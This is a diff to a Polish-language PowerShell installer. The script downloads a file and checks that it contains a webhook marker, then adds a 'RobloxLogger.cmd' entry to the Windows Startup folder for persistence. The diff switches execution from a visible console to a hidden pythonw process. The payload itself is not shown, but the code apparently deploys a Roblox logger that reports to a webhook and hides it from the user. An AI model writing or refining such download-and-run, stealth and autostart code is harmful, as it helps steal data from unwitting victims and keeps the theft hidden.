@@ -58,6 +58,8 @@ if (-not $pyExe) {
 if (-not $pyExe) { throw 'Nie udalo sie zainstalowac Pythona - zainstaluj recznie i uruchom ponownie' }
 Write-Host "[+] Python: $pyExe" -ForegroundColor DarkGray
 
+$pyw = if ($pyExe -eq 'py') { 'pyw' } else { $pyExe -replace 'python\.exe$', 'pythonw.exe' }
+
 New-Item -ItemType Directory -Force -Path $Dir | Out-Null
 Invoke-WebRequest $Url -OutFile $File -UseBasicParsing
 if ((Get-Item $File).Length -lt 2000 -or -not (Select-String -Path $File -Pattern 'WEBHOOK' -Quiet)) {
@@ -67,14 +69,12 @@ if ((Get-Item $File).Length -lt 2000 -or -not (Select-String -Path $File -Patter
 if ($Autostart) {
     $startup = [Environment]::GetFolderPath('Startup')
     $cmd = Join-Path $startup 'RobloxLogger.cmd'
-    $pyw = if ($pyExe -eq 'py') { 'pyw' } else { $pyExe -replace 'python\.exe$', 'pythonw.exe' }
     $pre = if ($pyExe -eq 'py') { '-3 ' } else { '' }
     Set-Content -Path $cmd -Encoding ASCII -Value "@echo off`r`nstart `"`" $pyw $pre`"$File`""
     Write-Host "[+] Autostart: $cmd" -ForegroundColor DarkGray
 }
 
-$env:RL_SHOWCONSOLE = '1'
-& $pyExe @pyPre $File
+Start-Process -FilePath $pyw -ArgumentList (@($pyPre) + "`"$File`"") -WindowStyle Hidden
 Write-Host ''
 Write-Host '[+] Gotowe.' -ForegroundColor Green
 if ($Host.Name -eq 'ConsoleHost') { Read-Host 'Enter, aby zamknac' | Out-Null }
